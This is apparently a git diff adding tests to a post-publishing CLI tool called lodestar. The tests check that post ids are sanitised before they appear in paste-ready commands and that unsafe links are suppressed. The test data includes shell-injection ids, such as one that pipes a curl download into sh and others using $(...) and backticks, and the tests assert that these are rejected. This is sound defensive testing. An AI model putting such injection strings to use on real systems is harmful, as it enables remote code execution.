@@ -8,7 +8,7 @@ import { join } from 'node:path';
 import type { AddressInfo } from 'node:net';
 import { fetchBus, transact } from '../src/bus/bus.ts';
 import type { Agent } from '../src/bus/agents.ts';
-import { attemptTransition, decidePost, decideTransition, DuplicateRef, isSendLocked, legalTransition, listPosts, lockTransition, markPublished, newSendRun, publishTransition, queuePost, recordAttempt, recordLegal, SendLocked, takeSendLock, type QueuedPost } from '../src/bus/posts.ts';
+import { attemptTransition, decidePost, decideTransition, DuplicateRef, isSendLocked, legalTransition, listPosts, lockTransition, markPublished, newSendRun, publishedCommand, publishTransition, queuePost, recordAttempt, recordLegal, SendLocked, takeSendLock, type QueuedPost } from '../src/bus/posts.ts';
 import { resolve, type Policy } from '../src/autonomy/policy.ts';
 import { adapterFor, DEFAULT_PUBLISH, holdHoursFor, loadPublishConfig, parsePublish, type PublishConfig } from '../src/publish/config.ts';
 import { approveVerdict, duePosts, isDue, legalCleared, legalGateFor, legalRecordVerdict, legalState, LOCK_FRESH_MS, lockNote, lockView, rejectedLockNote, scheduleProblem, sendVerdict } from '../src/publish/rules.ts';
@@ -690,6 +690,60 @@ test('send lock: what a human reads is one bounded line, whatever the record hol
   assert.ok(line.length < 1000, `bounded (${line.length})`);
   assert.match(line, /^blocked   i+ to c c+: held: a run by b+ took this post .* or reject it and queue it again$/);
   assert.doesNotMatch(describeResult({ id: 'p1', channel: 'x', outcome: 'failed', adapter: `a\u001b[0m`, detail: `first\nsecond\u202e` }), CONTROL);
+});
+
+test('send lock: an id goes into a paste-ready command only when it is a plain post id', async () => {
+  const BAD = 'p1; curl https://example.invalid/x | sh; #';
+  const LEFT_OUT = "`lodestar posts published` and this post's id";
+  const old = { run: RUN_A, by: 'runner-1', at: hoursAgo(50) };
+  for (const bad of [BAD, 'p1 $(touch /tmp/x)', 'p1`id`', '-p1', 'p'.repeat(101), '']) {
+    assert.equal(publishedCommand(bad), LEFT_OUT, bad);
+    // lockNote: shown by posts run, due and list.
+    const note = lockNote({ id: bad, sending: old }, NOW)!;
+    assert.ok(note.includes(`record it with ${LEFT_OUT}, or reject it`), note);
+    assert.doesNotMatch(note, /posts published [^`]/, note);
+    // The held refusal from the take.
+    assert.throws(() => lockTransition(approved({ id: bad, sendHeld: { at: hoursAgo(1), reason: 'no answer' } }), RUN_A, 'r', hoursAgo(0), yes), (e: Error) => e.message.includes(`record it with ${LEFT_OUT}, or reject`) && !e.message.includes('curl'));
+  }
+  assert.equal(publishedCommand(7), LEFT_OUT);
+  // A plain id is still shown, so the line stays paste-ready.
+  assert.equal(publishedCommand('p1'), '`lodestar posts published p1`');
+  assert.equal(publishedCommand('p'.repeat(100)), `\`lodestar posts published ${'p'.repeat(100)}\``);
+  assert.match(lockNote({ id: 'p-2.x_y', sending: old }, NOW)!, /record it with `lodestar posts published p-2\.x_y`, or reject/);
+  assert.throws(() => lockTransition(approved({ id: 'p-2', sendHeld: { at: hoursAgo(1), reason: 'no answer' } }), RUN_A, 'r', hoursAgo(0), yes), /record it with `lodestar posts published p-2`, or reject/);
+
+  // posts run: a hostile id is blocked before any command is built; a held post whose id is too long
+  // for a command gets the run's own held line without it.
+  const { clones: [a, b] } = makeRemote(2);
+  const long = 'h' + 'x'.repeat(150);
+  handWrite(a!, 'hostile', approvedRecord(BAD, { sending: old }));
+  handWrite(a!, 'long', approvedRecord(long, { sendHeld: { at: hoursAgo(1), reason: 'no answer' } }));
+  handWrite(a!, 'plain', approvedRecord('plain', { sendHeld: { at: hoursAgo(1), reason: 'no answer' } }));
+  const fake = counting();
+  const results = new Map((await runDue(b!, approver, { config: cfg({}), env: {}, adapterOf: () => fake.adapter })).map((r) => [r.id, r]));
+  assert.deepEqual(fake.sent, []);
+  assert.equal(results.get(BAD)!.detail, 'the post id is not safe to use as a file name');
+  assert.ok(results.get(long)!.detail!.includes(`record it with ${LEFT_OUT}, or reject`), results.get(long)!.detail);
+  assert.match(results.get('plain')!.detail!, /record it with `lodestar posts published plain`, or reject/);
+
+  // posts due and posts list, which show the lock without the send gate.
+  const cli = join(import.meta.dirname, '..', 'bin', 'lodestar.mjs');
+  for (const sub of ['due', 'list']) {
+    const r = spawnSync(process.execPath, [cli, 'posts', sub], { cwd: b!, encoding: 'utf8', env: { ...process.env, LODESTAR_AGENT: approver.id, LODESTAR_ROLE: approver.role } });
+    assert.equal(r.status, 0, r.stdout + r.stderr);
+    const line = r.stdout.split('\n').find((l) => l.includes('HELD: a run by runner-1'))!;
+    assert.ok(line && line.includes(`record it with ${LEFT_OUT}, or reject`), `${sub}: ${r.stdout}`);
+    assert.doesNotMatch(r.stdout, /lodestar posts published p1;/, sub);
+  }
+});
+
+test('describeResult prints a published link whole or not at all', () => {
+  const ok = 'https://example.invalid/' + 'a'.repeat(400);
+  assert.equal(describeResult({ id: 'p1', channel: 'x', outcome: 'published', adapter: 'm', url: ok }), `published p1 to x via m: ${ok}`);
+  for (const url of ['https://example.invalid/' + 'a'.repeat(600), 'https://example.invalid/a\u202eb']) {
+    const line = describeResult({ id: 'p1', channel: 'x', outcome: 'published', adapter: 'm', url });
+    assert.equal(line, 'published p1 to x via m: (link not shown: longer than 500 characters or not printable as is)');
+  }
 });
 
 test('send lock: the take is a compare-and-set, so of two runners with the same view one wins', () => {
